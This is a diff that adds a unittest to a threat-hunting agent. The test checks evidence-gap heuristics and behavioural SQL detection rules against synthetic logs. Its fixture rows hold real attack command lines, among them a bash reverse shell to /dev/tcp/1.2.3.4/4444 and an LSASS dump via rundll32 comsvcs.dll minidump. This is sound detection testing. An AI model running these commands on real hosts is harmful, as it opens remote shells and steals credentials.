@@ -802,6 +802,140 @@ class TestLangGraphFramework(unittest.TestCase):
             bconn.close()
             self.assertEqual(matched_dids, {"d_e1", "d_zc", "d_zs", "d_zf", "d_zx"})
 
+    def test_10_v13_judgment_logic_and_expanded_rule_buckets(self) -> None:
+        from submission_agent.evidence_store import EvidenceStore
+        from submission_agent.judgment_helpers import (
+            audit_ta_evidence_consistency,
+            compute_chain_gap_hints,
+            compute_evidence_risk_diagnostics,
+            has_unexplained_stage0_leads,
+        )
+        from submission_agent.log_store import ScenarioLogStore
+        from submission_agent.zircolite_tool import ZircoliteRunner, discover_rulesets, split_rulesets_by_log_type
+
+        # 1. P0: has_unexplained_stage0_leads
+        prof = {
+            "tier2_sigma_seeds": [{"rule": "BadCmd", "ev_ids": ["E001", "E009"]}],
+            "rita_hits": [{"cat": "beacon", "ev_id": "E010"}],
+        }
+        has_u, leads = has_unexplained_stage0_leads(prof, ["E001"])
+        self.assertTrue(has_u)
+        self.assertTrue(any("E009" in x for x in leads))
+        self.assertTrue(any("E010" in x for x in leads))
+        has_u2, _ = has_unexplained_stage0_leads(prof, ["E001", "E009", "E010"])
+        self.assertFalse(has_u2)
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            ls = ScenarioLogStore("v13_scen", idx_p, data_d)
+            ev = EvidenceStore(root / "ev13.db", scenario_id="v13_scen", run_id="r1")
+
+            # Build synthetic unified.db with 3 hosts where svchost.exe is fleet-wide prevalent
+            udb = root / "u13.db"
+            conn = sqlite3.connect(str(udb))
+            conn.execute(
+                "CREATE TABLE logs (did TEXT, dhost TEXT, dms INTEGER, dsource TEXT, dkind TEXT, dimg TEXT, dfile TEXT, ddstip TEXT)"
+            )
+            for idx_i in range(25):
+                h = f"wks-0{(idx_i % 3) + 1}"
+                conn.execute(
+                    "INSERT INTO logs VALUES (?, ?, ?, 'ecar', 'start', 'C:\\\\Windows\\\\System32\\\\svchost.exe', '', '')",
+                    (f"bg-{idx_i}", h, 1000 + idx_i),
+                )
+            conn.execute("INSERT INTO logs VALUES ('pr-0001', 'wks-01', 2000, 'ecar', 'start', 'C:\\\\temp\\\\evil.exe', '', '')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0002', 'wks-02', 2500, 'ecar', 'connect', 'C:\\\\temp\\\\beacon.exe', '', '198.51.100.5')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0004', 'wks-01', 1500, 'ecar', 'start', 'C:\\\\Windows\\\\System32\\\\svchost.exe', '', '')")
+            conn.execute("INSERT INTO logs VALUES ('z1', 'wks-02', 2505, 'zeek_ssl', 'ssl', '', '', '198.51.100.5')")
+            conn.commit()
+            conn.close()
+
+            ev.register_evidence("pr-0001", host="wks-01", ts_ms=2000, source="ecar", kind="start", summary="evil.exe", status="confirmed")
+            ev.register_evidence("pr-0002", host="wks-02", ts_ms=2500, source="ecar", kind="connect", summary="beacon connect", status="confirmed")
+            ev.register_evidence("pr-0004", host="wks-01", ts_ms=1500, source="ecar", kind="start", summary="svchost.exe", status="confirmed")
+
+            # 2. P0: compute_chain_gap_hints (multi-host without lateral + connect without zeek + missing steps)
+            gaps = compute_chain_gap_hints(udb, ev)
+            gap_types = {g["gap"] for g in gaps}
+            self.assertIn("missing_lateral_bridge", gap_types)
+            self.assertIn("missing_network_corroboration", gap_types)
+            self.assertIn("missing_attack_steps", gap_types)
+
+            # 3. P0: compute_evidence_risk_diagnostics flags high_host_prevalence on pr-0004 (E003)
+            diag = compute_evidence_risk_diagnostics(
+                udb,
+                ev,
+                {"isolated_ev_ids": ["E003"]},
+                tier1_ev_ids=["E001"],
+            )
+            self.assertTrue(diag["has_high_risk_non_tier1"])
+            by_ev = {x["ev_id"]: x for x in diag["flagged_items"]}
+            self.assertTrue(by_ev["E003"]["high_host_prevalence"])
+            self.assertTrue(by_ev["E003"]["isolated_in_graph"])
+
+            # 4. P0: audit_ta_evidence_consistency flags mismatched TA0006 on evil.exe
+            ev.apply_patch_ops(
+                op_id="op_ta_bad",
+                actor="chain_investigator",
+                ops=[{"op": "set_ta", "ta": "TA0006", "top_ev_ids": ["pr-0001"], "reason": "guess"}],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            ta_warns = audit_ta_evidence_consistency(ev, udb)
+            self.assertTrue(any(w["ta"] == "TA0006" and w["issue"] == "weak_or_mismatched_evidence" for w in ta_warns))
+            ev.close()
+
+            # 5. P1: discover_rulesets returns BOTH rulesets & split produces all 10 buckets
+            rules_dir = Path(__file__).resolve().parent.parent / "rules"
+            rs_list = discover_rulesets(rules_dir)
+            self.assertEqual([p.name for p in rs_list], ["final_rules.json", "sigma_high_precision.json"])
+            buckets = split_rulesets_by_log_type(rs_list, root / "routed10")
+            for b in ("sysmon", "security", "linux", "linux_auth", "web", "zeek_dns", "zeek_http", "zeek_ssl_x509", "zeek_smtp", "zeek_files_pe"):
+                self.assertIn(b, buckets, f"Missing bucket {b}")
+                self.assertTrue(buckets[b].is_file())
+
+            # _stage_syslog_bucket_jsonl stages syslog.log cleanly
+            sys_dir = data_d / "LNX-01"
+            sys_dir.mkdir(parents=True, exist_ok=True)
+            (sys_dir / "syslog.log").write_text(
+                "Mar  4 12:34:56 lnx-01 sshd[123]: Accepted password for root from 10.0.0.5 port 22 ssh2\n",
+                encoding="utf-8",
+            )
+            idx_obj = json.loads(idx_p.read_text(encoding="utf-8"))
+            idx_obj["pr-sys1"] = {"filepath": "data/LNX-01/syslog.log", "linenumber": 1}
+            idx_p.write_text(json.dumps(idx_obj), encoding="utf-8")
+            ls_sys = ScenarioLogStore("v13_sys", idx_p, data_d)
+            zr = ZircoliteRunner(ls_sys, root / "zr13")
+            sys_out = root / "sys.jsonl"
+            self.assertEqual(zr._stage_syslog_bucket_jsonl(["data/LNX-01/syslog.log"], sys_out), 1)
+            s_rec = json.loads(sys_out.read_text(encoding="utf-8").splitlines()[0])
+            self.assertEqual(s_rec["app"], "sshd")
+            self.assertEqual(s_rec["physical_record_id"], "pr-sys1")
+
+            # 6. P1: B01-B06 unified_rules.json behavioral SQL execution
+            ur = json.loads((rules_dir / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
+            b_rules = [r for r in ur if r["title"].startswith(("B01 ", "B02 ", "B03 ", "B04 ", "B05 ", "B06 "))]
+            self.assertEqual(len(b_rules), 6)
+            bdb = root / "b_rules.db"
+            bconn = sqlite3.connect(str(bdb))
+            bconn.execute(
+                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dms INTEGER)"
+            )
+            bconn.execute("INSERT INTO logs VALUES ('b1_w','web','h1','web','','','','','','POST','200','',1000)")
+            bconn.execute("INSERT INTO logs VALUES ('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','',2000)")
+            bconn.execute("INSERT INTO logs VALUES ('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','',3000)")
+            bconn.execute("INSERT INTO logs VALUES ('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','eviladmin','','','',4000)")
+            bconn.execute("INSERT INTO logs VALUES ('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','',5000)")
+            bconn.execute("INSERT INTO logs VALUES ('b5_l','security','srv1','login','4624','','','','admin','','','3',6000)")
+            bconn.execute("INSERT INTO logs VALUES ('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','',6100)")
+            bconn.execute("INSERT INTO logs VALUES ('b6','security','srv1','audit','1102','','','','','','','',7000)")
+            bconn.commit()
+            b_matched = set()
+            for r in b_rules:
+                for row in bconn.execute(r["rule"][0]).fetchall():
+                    b_matched.add(row[0])
+            bconn.close()
+            self.assertEqual(b_matched, {"b1_w", "b2", "b3", "b4", "b5_s", "b6"})
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
